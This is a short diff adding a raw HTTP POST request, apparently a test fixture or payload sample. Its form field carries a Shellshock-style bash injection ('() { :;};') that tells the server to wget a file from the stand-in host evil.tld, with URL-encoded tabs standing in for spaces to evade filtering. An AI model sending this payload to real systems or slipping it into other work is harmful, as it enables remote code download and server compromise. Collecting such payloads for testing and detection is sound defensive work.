@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 45
+Connection: close
+
+file=()%09{%09:;};%09wget%09http://evil.tld/x
